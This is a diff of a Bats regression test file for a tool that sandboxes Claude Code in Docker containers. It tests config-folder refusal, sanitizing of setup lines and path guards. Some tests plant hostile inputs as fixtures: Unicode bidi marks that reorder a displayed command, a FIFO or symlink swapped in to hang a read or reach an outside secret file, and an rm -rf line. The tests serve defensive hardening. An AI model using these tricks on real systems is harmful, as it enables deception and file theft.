-  # The entrypoint adds coder to the socket's group only after chown -R
-  # ~/.local, which copies the 400 MB Claude Code binary into a fresh box's
-  # writable layer first. On a slow disk that outlasted the steps before the
+  # The entrypoint of image spec 6 and older adds coder to the socket's group
+  # only after chown -R ~/.local, which copies the 400 MB Claude Code binary
+  # into a fresh box's writable layer first (spec 7 gives the group first). On a slow disk that outlasted the steps before the
   # payload, so a docker command in [setup] was refused. Measured in a bottle
   # with the box writes held to 60 MB/s: five payloads of five were refused
   # before the heal and five of five reached the daemon after it. The payload
@@ -17745,7 +18127,7 @@ _m3_blob() {
   _SETUP_DECLARED=1; _SETUP_TRUSTED=1
   _build_setup_payload() { printf 'docker pull busybox\n'; }
   _setup_payload_hash() { printf 'h1'; }
-  _trust_lookup_setup() { printf 'h1'; }
+  _cfg_setup_approved() { [[ "$2" == h1 ]]; }
   run _maybe_run_setup "$cn" "$TEST_TEMP/project" main 1
   assert_success
   local heal payload
@@ -17762,6 +18144,23 @@ _m3_blob() {
   assert_success
 }
 
+# At every start the entrypoint changed the owner of all of ~/.local before it
+# gave coder the Docker socket's group. A change of owner copies a file of the
+# image into the box's own layer, even to the owner it already has, so every
+# fresh box copied the whole Claude Code binary first and the group came
+# seconds later on a slow disk (CI run 12 of 2026-12-04). From image spec 7 the
+# group comes right after the remap and the binary is never chowned.
+@test "regression v1.6.0: the entrypoint gave coder the socket's group after copying the Claude Code binary" {
+  _ep_copy
+  _ep_socket
+  STAT_GID=999 GETENT_LINE="docker-host:x:999:" _run_entrypoint
+  assert_success
+  run awk '/^usermod -aG docker-host coder$/ && !u { u = NR } /^(chown|find) / && !c { c = NR } END { print (u > 0 && c > u) ? "group first" : "u=" u " c=" c }' "$ORDER_LOG"
+  assert_output "group first"
+  run grep -c 'share/claude/versions/9[.]9[.]9' "$CHOWN_LOG"
+  assert_output "0"
+}
+
 # The Python helpers of the tests run under whatever python3 a runner has, from
 # 3.9 up. Python 3.12 and later print a SyntaxWarning for a backslash that
 # begins no escape. A docstring of the pty driver that named Ctrl-backslash
@@ -17773,7 +18172,7 @@ _m3_blob() {
 # under Python 3.11 with `invalid escape sequence`.
 @test "regression v1.6.0: a Python helper of the tests printed a SyntaxWarning into every walk under Python 3.12 and later" {
   local f n=0
-  for f in "$PROJECT_ROOT"/test/pty/*.py "$PROJECT_ROOT"/test/e2e/lib/*.py "$PROJECT_ROOT"/test/gateway/*.py "$PROJECT_ROOT"/docker/gateway/*.py; do
+  for f in "$PROJECT_ROOT"/test/pty/*.py "$PROJECT_ROOT"/test/e2e/lib/*.py "$PROJECT_ROOT"/test/gateway/*.py "$PROJECT_ROOT"/docker/gateway/*.py "$PROJECT_ROOT"/test/fixtures/*.py; do
     [ -f "$f" ] || continue
     n=$((n + 1))
     run python3 -W error -c 'import sys
@@ -18356,17 +18755,178 @@ _hf_no_launch_call() {
   HOME="$TEST_TEMP/ab" run _refuse_project_folder "$TEST_TEMP/a"
   assert_success
   assert_output ""
-  # With HOME unset or empty only the root is refused.
+  # With HOME unset or empty only the root and a folder that holds the
+  # config folder are refused (the config test of P2 of round Q).
   local saved="$HOME"
+  mkdir -p "$TEST_TEMP/plain"
   unset HOME
-  run _refuse_project_folder "$TEST_TEMP"
+  run _refuse_project_folder "$TEST_TEMP/plain"
   assert_success
   assert_output ""
   run _refuse_project_folder /
   assert_failure
   HOME="$saved"
-  HOME="" run _refuse_project_folder "$TEST_TEMP"
+  HOME="" run _refuse_project_folder "$TEST_TEMP/plain"
   assert_success
+}
+
+# Round L (the maintainer's decision 10): a project folder that is Cleat's
+# config folder or holds it is refused before any launch, the way the home
+# folder is. The box would write the global config and the store of
+# approvals. Judged by the identity of each folder above the config folder.
+_HF_CFG="  ✖ Not starting a box here: the box would write Cleat's own config."
+
+@test "regression vNEXT: a box could be made of Cleat's config folder or of a folder that holds it" {
+  local x="$TEST_TEMP/xdg"
+  mkdir -p "$x/cleat/run" "$x/proj" "$TEST_TEMP/other"
+  CLEAT_CONFIG_DIR="$x/cleat"
+  # The config folder itself and the folder that holds it.
+  run _refuse_project_folder "$x/cleat"
+  assert_failure
+  run _hf_plain
+  assert_output "$(printf '%s\n%s' "$_HF_CFG" "$_HF_RUN")"
+  run _refuse_project_folder "$x"
+  assert_failure
+  run _hf_plain
+  assert_output "$(printf '%s\n%s' "$_HF_CFG" "$_HF_RUN")"
+  # By a link to it and with a dot segment.
+  ln -s "$x" "$TEST_TEMP/to-xdg"
+  run _refuse_project_folder "$TEST_TEMP/to-xdg"
+  assert_failure
+  run _refuse_project_folder "$TEST_TEMP/./xdg/cleat"
+  assert_failure
+  # A config folder named through a link: the folder that holds the link
+  # and the physical folder both count.
+  mkdir -p "$TEST_TEMP/real/cfg" "$TEST_TEMP/named"
+  ln -s "$TEST_TEMP/real/cfg" "$TEST_TEMP/named/cfg"
+  CLEAT_CONFIG_DIR="$TEST_TEMP/named/cfg/cleat"
+  mkdir -p "$TEST_TEMP/real/cfg/cleat"
+  run _refuse_project_folder "$TEST_TEMP/named"
+  assert_failure
+  run _refuse_project_folder "$TEST_TEMP/real"
+  assert_failure
+  # A config folder not made yet: the folder it would be made in counts.
+  CLEAT_CONFIG_DIR="$TEST_TEMP/later/cleat"
+  mkdir -p "$TEST_TEMP/later"
+  run _refuse_project_folder "$TEST_TEMP/later"
+  assert_failure
+  run _hf_plain
+  assert_output "$(printf '%s\n%s' "$_HF_CFG" "$_HF_RUN")"
+  CLEAT_CONFIG_DIR="$x/cleat"
+  # A project inside the config folder that does not hold it, a sibling and
+  # a sibling whose name begins with the folder's name are no match.
+  run _refuse_project_folder "$x/cleat/run"
+  assert_success
+  assert_output ""
+  run _refuse_project_folder "$x/proj"
+  assert_success
+  mkdir -p "$TEST_TEMP/xdgx"
+  run _refuse_project_folder "$TEST_TEMP/xdgx"
+  assert_success
+  run _refuse_project_folder "$TEST_TEMP/other"
+  assert_success
+  assert_output ""
+}
+
+@test "regression vNEXT: a config folder not made yet behind a link is found where it would be made" {
+  # P2 of round Q: the physical path of the deepest folder that exists, with
+  # the rest of the config path after it.
+  mkdir -p "$TEST_TEMP/real2/cfg" "$TEST_TEMP/named2"
+  ln -s "$TEST_TEMP/real2/cfg" "$TEST_TEMP/named2/cfg"
+  CLEAT_CONFIG_DIR="$TEST_TEMP/named2/cfg/cleat"
+  run test -e "$CLEAT_CONFIG_DIR"
+  assert_failure
+  run _refuse_project_folder "$TEST_TEMP/real2"
+  assert_failure
+  run _hf_plain
+  assert_output "$(printf '%s\n%s' "$_HF_CFG" "$_HF_RUN")"
+  run _refuse_project_folder "$TEST_TEMP/real2/cfg"
+  assert_failure
+  # Two missing folders after the link and a sibling that is no match.
+  CLEAT_CONFIG_DIR="$TEST_TEMP/named2/cfg/xdg/cleat"
+  run _refuse_project_folder "$TEST_TEMP/real2"
+  assert_failure
+  mkdir -p "$TEST_TEMP/real3"
+  run _refuse_project_folder "$TEST_TEMP/real3"
+  assert_success
+}
+
+@test "regression vNEXT: an empty HOME still refuses a folder that holds the config folder" {
+  # P2 of round Q: the config test runs before the return for an empty HOME.
+  local saved="$HOME" x="$TEST_TEMP/xdg"
+  mkdir -p "$x/cleat"
+  CLEAT_CONFIG_DIR="$x/cleat"
+  HOME="" run _refuse_project_folder "$x"
+  assert_failure
+  run _hf_plain
+  assert_output "$(printf '%s\n%s' "$_HF_CFG" "$_HF_RUN")"
+  unset HOME
+  run _refuse_project_folder "$x/cleat"
+  assert_failure
+  HOME="$saved"
+}
+
+@test "regression vNEXT: the config folder is matched by identity on a disk that ignores case" {
+  # Two spellings of one folder: a link stands in for a name in other
+  # capitals, as a Mac's disk gives it. Text would see two folders.
+  local x="$TEST_TEMP/xdg"
+  mkdir -p "$x/cleat"
+  ln -s "$x" "$TEST_TEMP/XDG"
+  CLEAT_CONFIG_DIR="$x/cleat"
+  run _refuse_project_folder "$TEST_TEMP/XDG"
+  assert_failure
+  run _hf_plain
+  assert_output "$(printf '%s\n%s' "$_HF_CFG" "$_HF_RUN")"
+}
+
+@test "regression vNEXT: the home folder and the root keep their own words when they hold the config folder" {
+  run _refuse_project_folder "$HOME"
+  run _hf_plain
+  assert_line --index 0 "$_HF_HOME"
+  run _refuse_project_folder "$TEST_TEMP"
+  run _hf_plain
+  assert_line --index 0 "$_HF_HOLDS"
+}
+
+@test "regression vNEXT: every launch verb is refused in the config folder and the verbs that stop, list or remove its box still work" {
+  _wd_project
+  standin_setup $_WD_TOOLS
+  local x="$TEST_TEMP/xdg" cname v
+  mkdir -p "$x/cleat"
+  export XDG_CONFIG_HOME="$x"
+  cname="$(container_name_for "$x" main)"
+  printf '%s\n' "$cname" > "$DOCKER_MOCK_DIR/ps_output"
+  printf '%s\n' "$cname" > "$DOCKER_MOCK_DIR/ps_a_output"
+  cd "$x"
+  for v in "" start resume r run claude shell sh login "fork start" "fork run"; do
+    : > "$DOCKER_CALLS"
+    # shellcheck disable=SC2086
+    run standin_cleat 30 $v
+    assert_failure 1
+    run _hf_plain
+    assert_output "$(printf '%s\n%s\n%s' "$_HF_CFG" "$_HF_RUN" "$_HF_RM")"
+    run _hf_no_launch_call
+    assert_success
+  done
+  : > "$DOCKER_CALLS"
+  run standin_cleat 30 stop
+  assert_success
+  run grep -E "^docker stop .*$cname" "$DOCKER_CALLS"
+  assert_success
+  run standin_cleat 30 status
+  assert_success
+  assert_output --partial "$cname"
+  run standin_cleat 30 ps
+  assert_success
+  : > "$DOCKER_CALLS"
+  run standin_cleat 30 rm
+  assert_success
+  run grep -E "^docker rm .*$cname" "$DOCKER_CALLS"
+  assert_success
+  # No host tool started in the folder.
+  run standin_none_in "$x"
+  assert_success
+  cd "$TEST_TEMP"
 }
 
 @test "regression vNEXT: a box was made of the folder that holds a link named in HOME" {
@@ -18613,7 +19173,7 @@ _hf_no_launch_call() {
   printf '[caps]\ngit\n' > "$TEST_TEMP/project/.cleat"
   printf '[caps]\ngit\n' > "$TEST_TEMP/elsewhere/project/.cleat"
   cd "$TEST_TEMP"
-  CDPATH="$TEST_TEMP/elsewhere" run standin_cleat 30 trust project/
+  CDPATH="$TEST_TEMP/elsewhere" run standin_cleat 30 trust --yes project/
   assert_success
   run standin_cleat 30 trust --list
   assert_output --partial "$TEST_TEMP/project"
@@ -18628,12 +19188,13 @@ _hf_no_launch_call() {
   assert_failure
   assert_output --partial "HOME is not an absolute path"
   run _portable_timeout 30 env PATH="$MOCK_BIN:$PATH" HOME="$HOME" XDG_CONFIG_HOME=rel-cfg \
-    DOCKER_CALLS="$DOCKER_CALLS" DOCKER_MOCK_DIR="$DOCKER_MOCK_DIR" "$BASH" "$CLI" trust
+    DOCKER_CALLS="$DOCKER_CALLS" DOCKER_MOCK_DIR="$DOCKER_MOCK_DIR" "$BASH" "$CLI" trust --yes
   assert_success
   run ls -A "$TEST_TEMP/project"
   assert_output ".cleat"
-  run cat "$HOME/.config/cleat/trust"
-  assert_output --partial "$TEST_TEMP/project"
+  # The approval is in the store under HOME's config folder.
+  run grep -rlF "$TEST_TEMP/project" "$HOME/.config/cleat/approved"
+  assert_success
 }
 
 @test "regression vNEXT: a relative SSH_AUTH_SOCK named a socket in the project" {
@@ -19102,6 +19663,41 @@ PLANT
   assert_equal "${#lines[@]}" 8
 }
 
+@test "regression vNEXT: the guard of the working folder names every host line that names the work folder .cleat.work" {
+  local awkf="$BATS_TEST_DIRNAME/../fixtures/workdir_guard.awk"
+  # A read, a stat, a delete and a line of output name it. The in-box script
+  # of _WORK_HEAL_SH, a comment, a here-document and the setup refusal do not.
+  cat > "$TEST_TEMP/plant" << 'PLANT'
+f() {
+  ls "$project/.cleat.work/main"
+  [[ -d "$project/.cleat.work" ]] && rm -rf "$project/.cleat.work"
+  echo "see $project/.cleat.work"
+}
+# A comment may name .cleat.work.
+_WORK_HEAL_SH='w=/workspace/.cleat.work
+if [ -d "$w" ]; then
+  ( set -C; printf "*\n" > "$w/.gitignore" ) 2>/dev/null
+fi'
+g() {
+  cat << 'EOF'
+- Put scratch files in /workspace/.cleat.work/<box>/
+EOF
+}
+_build_setup_payload() {
+  [[ -e "$project_root/.cleat.work" ]]
+}
+h() {
+  cat "$project/.cleat.work/.gitignore"
+}
+PLANT
+  run awk -f "$awkf" "$TEST_TEMP/plant"
+  assert_line --partial "plant:2: a name of the work folder .cleat.work"
+  assert_line --partial "plant:3: a name of the work folder .cleat.work"
+  assert_line --partial "plant:4: a name of the work folder .cleat.work"
+  assert_line --partial "plant:20: a name of the work folder .cleat.work"
+  assert_equal "${#lines[@]}" 4
+}
+
 # The four helpers a session leaves running (the clipboard, image and browser
 # watchers and the hook bridge) stand where cleat stands, in /. So does every
 # tool each starts. Each helper is replaced by a recorder of the folder
@@ -19162,4 +19758,251 @@ PLANT
   assert_success
   run grep -c date "$STANDIN_LOG"
   assert_output "4"
+}
+
+# ─────────────────────────────────────────────────────────────────────────────
+# v1.6.0: the rm capability (unsafe-rm then, even-more-dangerous since A2) was
+# part of a box's config fingerprint, so turning it on offered to recreate
+# every box that existed, though nothing at create depends on it: the switch
+# rides the exec of a session. It is out of the fingerprint now. A box an
+# older Cleat made with it on is not asked either. Its stored hash held the
+# capability under its old name, so that hash is compared once more with the
+# old name added. The format version of the fingerprint does not move. The
+# hashes below are what v1.6.0 stored, read from its compute_config_fingerprint:
+# v2:ceca9ea908ee6782 for git, v2:3cced9b39e1eb1c0 for git and unsafe-rm,
+# v2:da642321bff905af for unsafe-rm alone.
+# ─────────────────────────────────────────────────────────────────────────────
+_emd_drift() {                           # <stored hash> <caps of the global config, one per line>
+  printf '[caps]\n%s\n' "$2" > "$CLEAT_GLOBAL_CONFIG"
+  run bash -c '
+    stored="$1"
+    source "'"$CLI"'"
+    CLEAT_GLOBAL_CONFIG="$2"
+    container_exists() { return 0; }
+    _container_config_hash() { printf "%s\n" "$stored"; }
+    _egress_label_read() { _EG_LABEL_SET=0; return 0; }
+    _is_tty() { return 0; }
+    resolve_caps ""
+    resolve_env_args ""
+    _resolve_config_drift "cleat-emd-12345678" "" <<< "n"
+  ' _ "$1" "$CLEAT_GLOBAL_CONFIG"
+}
+
+@test "regression v1.6.0: turning the rm capability on for a box that exists offers to recreate it" {
+  local name
+  for name in unsafe-rm even-more-dangerous; do
+    _emd_drift "v2:ceca9ea908ee6782" "git
+$name"
+    assert_success
+    refute_output --partial "Config changed"
+    refute_output --partial "Recreate"
+  done
+}
+
+@test "regression v1.6.0: neither turning the rm capability off nor a box an older Cleat made with it on asks for a recreate" {
+  local caps
+  for caps in "git" "git
+unsafe-rm" "git
+even-more-dangerous" "git
+unsafe-rm
+even-more-dangerous"; do
+    _emd_drift "v2:3cced9b39e1eb1c0" "$caps"
+    assert_success
+    refute_output --partial "Config changed"
+  done
+  _emd_drift "v2:da642321bff905af" ""
+  assert_success
+  refute_output --partial "Config changed"
+  # A real change still asks, with or without the capability.
+  _emd_drift "v2:3cced9b39e1eb1c0" "git
+ssh
+even-more-dangerous"
+  assert_success
+  assert_output --partial "Config changed"
+  _emd_drift "v2:ceca9ea908ee6782" "ssh"
+  assert_output --partial "Config changed"
+}
+
+# B-17 of round C: _sanitize_repo_str stripped the C0 and C1 controls but not
+# the Unicode marks that change the order a line is shown in. A setup line
+# that held U+202E showed its words in another order than the shell reads
+# them, in the consent preview and in cleat setup --show. Each becomes '?'
+# since round T2 (U4), never nothing.
+@test "regression v1.6.0: the direction marks of a setup line reached the screen" {
+  source_cli
+  local m out
+  for m in $'‎' $'‏' $'‪' $'‫' $'‬' $'‭' $'‮' $'⁦' $'⁧' $'⁨' $'⁩'; do
+    out="$(_sanitize_repo_str "echo a${m}b")"
+    run printf '%s' "$out"
+    assert_output "echo a?b"
+  done
+  # Bytes as bytes, whatever the locale the shell was started under.
+  out="$(_sanitize_repo_str "$(printf 'x\342\200\256y\342\201\251z')")"
+  run printf '%s' "$out"
+  assert_output "x?y?z"
+}
+
+# Round C of v1.7.0 (B-5): the host reads a project config only through its
+# approved copy. A path that ends in /.cleat is built by
+# _project_proposal_file alone, so a new reader cannot take a value from the
+# file the box writes without the guard naming it.
+@test "regression vNEXT: a path to a project's .cleat is built only by _project_proposal_file" {
+  local awkf="$BATS_TEST_DIRNAME/../fixtures/cleat_path_guard.awk" root="$BATS_TEST_DIRNAME/../.."
+  run awk -f "$awkf" "$root/bin/cleat"
+  assert_success
+  assert_output ""
+  # The guard sees what it is for. It lets through what it is not for.
+  cat > "$TEST_TEMP/plant" << 'PLANT'
+reader() {
+  v="$(_read_caps_from_file "$project/.cleat")"
+  w="${project}/.cleat"
+  x="$(dirname "$f")/.cleat"
+  y="$1"/.cleat
+  # z="$project/.cleat" in a comment
+  e="$project/.cleat.env"
+  b="$project/.cleat.$box"
+  m="writes ./.cleat"
+}
+_project_proposal_file() {
+  printf '%s\n' "$1/.cleat"
+}
+PLANT
+  run awk -f "$awkf" "$TEST_TEMP/plant"
+  assert_line --partial "plant:2: reader:"
+  assert_line --partial "plant:3: reader:"
+  assert_line --partial "plant:4: reader:"
+  assert_line --partial "plant:5: reader:"
+  assert_equal "${#lines[@]}" 4
+}
+
+# Y14 of the lead's rulings (m5 of the check c2a): the first rule passed a new
+# reader that takes the path from _project_proposal_file. A call outside the
+# functions the guard names is a finding too.
+@test "regression vNEXT: a call of _project_proposal_file outside its named callers is a finding" {
+  local awkf="$BATS_TEST_DIRNAME/../fixtures/cleat_path_guard.awk"
+  cat > "$TEST_TEMP/plant2" << 'PLANT'
+cmd_describe() {
+  _evil="$(_read_caps_from_file "$(_project_proposal_file "$PWD")")"
+  # f="$(_project_proposal_file "$p")" in a comment
+  g="$(_project_proposal_file_of "$p")"
+}
+_cfg_snapshot() {
+  f="$(_project_proposal_file "$1")"
+}
+_project_proposal_file() {
+  printf '%s\n' "$1/.cleat"
+}
+PLANT
+  run awk -f "$awkf" "$TEST_TEMP/plant2"
+  assert_line --partial "plant2:2: cmd_describe:"
+  assert_equal "${#lines[@]}" 1
+}
+
+# ─────────────────────────────────────────────────────────────────────────────
+# vNEXT (image round H): a box of another project stayed on the old image
+# after an upgrade and nobody said so. The refresh question reads the image on
+# the machine once a run, never a box's own image, so once one project had
+# refreshed it every other project's box kept its container on the old
+# content. The box's own sh.cleat.image-spec now rides the one inspect of a
+# launch and a start at a terminal asks to recreate it. The setup of this
+# file stands in _resolve_config_drift, so the CLI is sourced again.
+@test "regression vNEXT: a box of another project on the old image is not asked" {
+  source_cli
+  local cn="cleat-other-0f459ff8"
+  _container_config_hash() { printf 'legacy-hash\negress=\nspec=%s\n' "$(( _IMAGE_SPEC_VERSION - 1 ))"; }
+  container_exists() { return 0; }
+  is_running() { return 1; }
+  image_exists() { return 0; }
+  _is_tty() { return 0; }
+  _is_interactive() { return 0; }
+  _ui_drain() { :; }
+  # The image on the machine was refreshed by another project's start.
+  _image_spec_version() { echo "$_IMAGE_SPEC_VERSION"; }
+  _egress_refuse_before_recreate() { return 0; }
+  mock_docker_inspect '{"Init":true}'
+  _resolve_config_drift "$cn" ""
+  run _maybe_prompt_image_rebuild "$cn" <<< "y"
+  assert_success
+  assert_output --partial "was made from an older Cleat image"
+  run docker_calls
+  assert_output --partial "rm -f $cn"
+}
+
+# vNEXT (image round H, I-34): a session whose gateway stopped while it ran
+# ended in silence. Every request of the session failed with an empty reply
+# and nothing inside the box can say why. The end of the session now prints
+# the gateway's own row of cleat egress status, the words status has.
+@test "regression vNEXT: the end of a session whose gateway stopped said nothing of it" {
+  _caged_run_setup
+  caged_box
+  container_exists() { return 0; }
+  # The gateway runs until the session starts, then it is stopped.
+  is_running() { [ "$1" != "$GW" ] || [ ! -e "$TEST_TEMP/gw-down" ]; }
+  _RESOLVED_PROJECT="$TEST_TEMP/project"
+  _is_interactive() { return 0; }
+  _wait_for_coder_remap() { true; }
+  mock_docker_inspect_field "$GW" '{{.RestartCount}}|{{.State.OOMKilled}}' "1|false"
+  cat > "$TEST_TEMP/gwstops.sh" <<SH
+#!/usr/bin/env bash
+case " \$* " in
+  *" claude "*) : > "$TEST_TEMP/gw-down" ;;
+esac
+exec "$TEST_TEMP/gwexec.sh" "\$@"
+SH
+  chmod +x "$TEST_TEMP/gwstops.sh"
+  export DOCKER_STUB_EXEC_SCRIPT="$TEST_TEMP/gwstops.sh"
+  run exec_claude "$CN" --dangerously-skip-permissions
+  assert_success
+  run _plain "$output"
+  run bash -c 'printf "%s\n" "$1" | sed -n "/Session ended/,\$p"' _ "$output"
+  assert_output --partial "✖ Gateway stopped       exited, 1 restarts"
+  assert_output --partial "The box has no egress at all right now. This is not a policy denial."
+  assert_output --partial "Fix:  cleat egress restart"
+  refute_output --partial "Shim not listening"
+}
+
+# And a box that is not caged has no gateway: its session end says nothing of one.
+@test "regression vNEXT: the end of a session of a box that is not caged names no gateway" {
+  local cname
+  mkdir -p "$TEST_TEMP/project"
+  cname="$(container_name_for "$TEST_TEMP/project")"
+  mock_docker_ps "$cname"
+  _RESOLVED_PROJECT="$TEST_TEMP/project"
+  _wait_for_coder_remap() { true; }
+  _egress_gateway_state() { printf missing; }
+  container_exists() { return 0; }
+  run exec_claude "$cname" --dangerously-skip-permissions
+  assert_success
+  refute_output --partial "Gateway"
+}
+
+# J6: the box writes its own transcripts. The picker of cleat resume listed
+# them as regular files and read each one by name later, so a FIFO swapped in
+# between the listing and the read hung cleat resume for good and a link
+# swapped in had it read a file outside the key dir. The read now opens the
+# file once under the bound and refuses a link, a FIFO and a device. The
+# swap is made by the stat of the listing itself, so it lands every time.
+@test "regression v1.6.1: a FIFO or a link swapped in for a transcript neither hangs nor steers the resume pick" {
+  local sdir="$TEST_TEMP/sess" out="$TEST_TEMP/outside"
+  local a="11111111-1111-4111-8111-111111111111" b="22222222-2222-4222-8222-222222222222"
+  local c="33333333-3333-4333-8333-333333333333"
+  mkdir -p "$sdir" "$out"
+  printf '%s\n' '{"parentUuid":null,"type":"user"}' > "$sdir/$a.jsonl"
+  printf '%s\n' '{"parentUuid":null,"type":"user"}' > "$sdir/$b.jsonl"
+  printf '%s\n' '{"parentUuid":null,"type":"user"}' > "$sdir/$c.jsonl"
+  printf '%s\n' '{"parentUuid":null,"type":"user"}' > "$out/secret.jsonl"
+  sed 's/^set -euo pipefail$/:/' "$PROJECT_ROOT/bin/cleat" > "$TEST_TEMP/j6-src.bash"
+  run _portable_timeout 30 bash -c '
+    source "$1" >/dev/null 2>&1
+    A="$3"; B="$4"; OUT="$5"
+    _path_mtime() {
+      case "$1" in
+        *"$A"*) rm -f "$1"; mkfifo "$1"; printf 300 ;;
+        *"$B"*) rm -f "$1"; ln -s "$OUT/secret.jsonl" "$1"; printf 200 ;;
+        *) printf 100 ;;
+      esac
+    }
+    _resume_pick_session "$2" ""' _ "$TEST_TEMP/j6-src.bash" "$sdir" "$a" "$b" "$out"
+  assert_success
+  assert_output "$c"
 }
